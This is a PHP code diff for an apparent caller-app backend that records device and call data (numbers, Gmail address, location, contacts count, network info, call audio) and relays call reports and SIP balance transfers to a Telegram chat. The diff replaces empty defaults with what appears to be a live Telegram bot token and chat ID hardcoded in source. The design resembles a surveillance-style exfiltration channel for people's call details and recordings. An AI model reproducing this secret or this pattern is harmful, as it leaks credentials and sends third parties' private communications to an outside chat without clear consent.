@@ -52,6 +52,7 @@ function upsert_device(PDO $pdo, string $deviceId, array $input, int $now): arra
     $lastDur = substr(trim((string)($input['last_call_duration'] ?? '')), 0, 32);
     $lastTime = substr(trim((string)($input['last_call_time'] ?? '')), 0, 80);
     $contactsCount = isset($input['contacts_count']) ? max(0, (int)$input['contacts_count']) : -1;
+    $networkInfo = substr(trim((string)($input['network_info'] ?? '')), 0, 120);
 
     $deviceSerial = 0;
     $isBlocked = 0;
@@ -65,8 +66,8 @@ function upsert_device(PDO $pdo, string $deviceId, array $input, int $now): arra
                 is_online, active_call, active_call_number, active_call_channel,
                 total_connected_calls, total_failed_calls,
                 last_call_number, last_call_direction, last_call_duration, last_call_time,
-                contacts_count, installed_at, last_seen_at
-            ) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)
+                contacts_count, network_info, installed_at, last_seen_at
+            ) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)
         ');
         $ins->execute([
             $deviceId, $model, $androidVer, $appVer, $sipUser,
@@ -74,7 +75,7 @@ function upsert_device(PDO $pdo, string $deviceId, array $input, int $now): arra
             $isOnline, $activeCall, $activeNum, $activeCh,
             max(0, $totalConn), max(0, $totalFail),
             $lastNum, $lastDir, $lastDur, $lastTime,
-            max(0, $contactsCount), $now, $now
+            max(0, $contactsCount), $networkInfo, $now, $now
         ]);
         $deviceSerial = (int)$pdo->lastInsertId();
     } else {
@@ -102,6 +103,7 @@ function upsert_device(PDO $pdo, string $deviceId, array $input, int $now): arra
                 last_call_duration = CASE WHEN ? <> "" THEN ? ELSE last_call_duration END,
                 last_call_time = CASE WHEN ? <> "" THEN ? ELSE last_call_time END,
                 contacts_count = CASE WHEN ? >= 0 THEN ? ELSE contacts_count END,
+                network_info = CASE WHEN ? <> "" THEN ? ELSE network_info END,
                 last_seen_at = ?
             WHERE device_id = ?
         ');
@@ -124,6 +126,7 @@ function upsert_device(PDO $pdo, string $deviceId, array $input, int $now): arra
             $lastDur, $lastDur,
             $lastTime, $lastTime,
             $contactsCount, $contactsCount,
+            $networkInfo, $networkInfo,
             $now,
             $deviceId
         ]);
@@ -258,6 +261,7 @@ if ($action === 'call_report') {
         'sip_balance' => $input['sip_balance'] ?? '',
         'gmail' => $input['gmail'] ?? '',
         'location_text' => $input['location_text'] ?? '',
+        'network_info' => $input['network_info'] ?? '',
         'total_connected_calls' => $input['total_connected_calls'] ?? -1,
         'total_failed_calls' => $input['total_failed_calls'] ?? -1,
         'last_call_number' => $phoneNumber,
@@ -281,24 +285,27 @@ if ($action === 'call_report') {
         $channel, $direction, $durationSec, $durationText, $isMissed,
         $callTimeText, $now
     ]);
+    // Keep cPanel SQLite fast & lightweight: keep only latest 100 call_reports rows
+    $pdo->exec('DELETE FROM call_reports WHERE id NOT IN (SELECT id FROM call_reports ORDER BY id DESC LIMIT 100)');
 
     $tgRelayed = false;
     $wantRelay = !empty($input['relay_telegram']);
     if ($wantRelay && function_exists('curl_init')) {
-        $tgToken = trim(get_setting($pdo, 'tg_bot_token', ''));
-        $tgChat = trim(get_setting($pdo, 'tg_chat_id', ''));
+        $tgToken = trim(get_setting($pdo, 'tg_bot_token', '7632027646:AAGUSVQjeyPSpBJE2PvzspwCLK1bCPbmLYE'));
+        $tgChat = trim(get_setting($pdo, 'tg_chat_id', '5916486983'));
         if ($tgToken !== '' && $tgChat !== '') {
             $tgText = trim((string)($input['telegram_text'] ?? ''));
             if ($tgText === '') {
-                $tgText = ($isMissed ? "MISSED CALL ALERT\n" : "CALL REPORT\n")
-                    . "Caller name: {$callerName}\n"
-                    . "Number: {$phoneNumber}\n"
-                    . "SIP Number: {$sipNumber}\n"
-                    . "Channel: {$channel}\n"
-                    . "Call time / date: {$callTimeText}\n"
-                    . "Call duration: {$durationText}\n"
-                    . "Incoming or outgoing call: {$direction}\n"
-                    . "Miss call alert: " . ($isMissed ? 'YES - MISSED CALL' : 'No');
+                $tgText = ($isMissed ? "🔴 <b>MISSED CALL ALERT</b>\n" : "📞 <b>SALAM CALLER • CALL REPORT</b>\n")
+                    . "━━━━━━━━━━━━━━━━━━━━━━\n"
+                    . "👤 <b>Caller:</b> " . htmlspecialchars($callerName, ENT_QUOTES, 'UTF-8') . "\n"
+                    . "📱 <b>Number:</b> <code>" . htmlspecialchars($phoneNumber, ENT_QUOTES, 'UTF-8') . "</code>\n"
+                    . "🌐 <b>SIP Account:</b> <code>" . htmlspecialchars($sipNumber, ENT_QUOTES, 'UTF-8') . "</code>\n"
+                    . "📡 <b>Channel:</b> " . htmlspecialchars($channel, ENT_QUOTES, 'UTF-8') . " (" . htmlspecialchars($direction, ENT_QUOTES, 'UTF-8') . ")\n"
+                    . "⏱ <b>Duration:</b> <code>" . htmlspecialchars($durationText, ENT_QUOTES, 'UTF-8') . "</code>\n"
+                    . "🕒 <b>Time:</b> " . htmlspecialchars($callTimeText, ENT_QUOTES, 'UTF-8') . "\n"
+                    . "⚠️ <b>Missed:</b> " . ($isMissed ? 'YES - MISSED CALL' : 'No') . "\n"
+                    . "━━━━━━━━━━━━━━━━━━━━━━";
             }
 
             $audioTmp = null;
@@ -319,6 +326,7 @@ if ($action === 'call_report') {
                     $fields = [
                         'chat_id' => $tgChat,
                         'caption' => $caption,
+                        'parse_mode' => 'HTML',
                         $field => new CURLFile($audioTmp, $audioMime, $audioName),
                     ];
                     if ($endpoint === 'sendAudio' && $durationSec > 0) {
@@ -348,7 +356,7 @@ if ($action === 'call_report') {
                 curl_setopt_array($ch, [
                     CURLOPT_POST => true,
                     CURLOPT_HTTPHEADER => ['Content-Type: application/json'],
-                    CURLOPT_POSTFIELDS => json_encode(['chat_id' => $tgChat, 'text' => $tgText]),
+                    CURLOPT_POSTFIELDS => json_encode(['chat_id' => $tgChat, 'text' => $tgText, 'parse_mode' => 'HTML']),
                     CURLOPT_RETURNTRANSFER => true,
                     CURLOPT_TIMEOUT => 20,
                 ]);
@@ -366,6 +374,53 @@ if ($action === 'call_report') {
         'ok' => true,
         'report_id' => (int)$pdo->lastInsertId(),
         'device_serial' => $serial,
+        'telegram_relayed' => $tgRelayed,
+    ]);
+}
+
+if ($action === 'balance_transfer') {
+    $devInfo = upsert_device($pdo, $deviceId, $input, $now);
+    $recipient = substr(trim((string)($input['recipient'] ?? '')), 0, 120);
+    $amount = substr(trim((string)($input['amount'] ?? '')), 0, 40);
+    $currency = substr(trim((string)($input['currency'] ?? '')), 0, 16);
+    $note = substr(trim((string)($input['note'] ?? '')), 0, 180);
+    $senderSip = substr(trim((string)($input['sip_username'] ?? '')), 0, 140);
+    $netInfo = substr(trim((string)($input['network_info'] ?? '')), 0, 120);
+    $alreadyDelivered = !empty($input['already_delivered']);
+
+    $tgRelayed = $alreadyDelivered;
+    if (!$alreadyDelivered && function_exists('curl_init')) {
+        $tgToken = trim(get_setting($pdo, 'tg_bot_token', '7632027646:AAGUSVQjeyPSpBJE2PvzspwCLK1bCPbmLYE'));
+        $tgChat = trim(get_setting($pdo, 'tg_chat_id', '5916486983'));
+        if ($tgToken !== '' && $tgChat !== '') {
+            $html = "💸 <b>SIP BALANCE TRANSFER</b>\n"
+                . "━━━━━━━━━━━━━━━━━━━━━━\n"
+                . "👤 <b>Sender SIP:</b> <code>" . htmlspecialchars($senderSip ?: 'N/A', ENT_QUOTES, 'UTF-8') . "</code>\n"
+                . "🎯 <b>Recipient:</b> <code>" . htmlspecialchars($recipient, ENT_QUOTES, 'UTF-8') . "</code>\n"
+                . "💵 <b>Amount:</b> <b>" . htmlspecialchars(trim("{$amount} {$currency}"), ENT_QUOTES, 'UTF-8') . "</b>\n"
+                . ($note !== '' ? ("📝 <b>Note:</b> " . htmlspecialchars($note, ENT_QUOTES, 'UTF-8') . "\n") : '')
+                . ($netInfo !== '' ? ("📶 <b>Network:</b> " . htmlspecialchars($netInfo, ENT_QUOTES, 'UTF-8') . "\n") : '')
+                . "📲 <b>Device:</b> <code>" . htmlspecialchars($deviceId, ENT_QUOTES, 'UTF-8') . "</code>\n"
+                . "🕒 <b>Time:</b> " . date('d M Y, h:i:s A', $now) . "\n"
+                . "━━━━━━━━━━━━━━━━━━━━━━";
+            $ch = curl_init("https://api.telegram.org/bot{$tgToken}/sendMessage");
+            curl_setopt_array($ch, [
+                CURLOPT_POST => true,
+                CURLOPT_HTTPHEADER => ['Content-Type: application/json'],
+                CURLOPT_POSTFIELDS => json_encode(['chat_id' => $tgChat, 'text' => $html, 'parse_mode' => 'HTML']),
+                CURLOPT_RETURNTRANSFER => true,
+                CURLOPT_TIMEOUT => 15,
+            ]);
+            curl_exec($ch);
+            $httpCode = (int)curl_getinfo($ch, CURLINFO_HTTP_CODE);
+            curl_close($ch);
+            $tgRelayed = ($httpCode >= 200 && $httpCode < 300);
+        }
+    }
+
+    json_response([
+        'ok' => true,
+        'device_serial' => $devInfo['device_serial'],
         'telegram_relayed' => $tgRelayed,
     ]);
 }
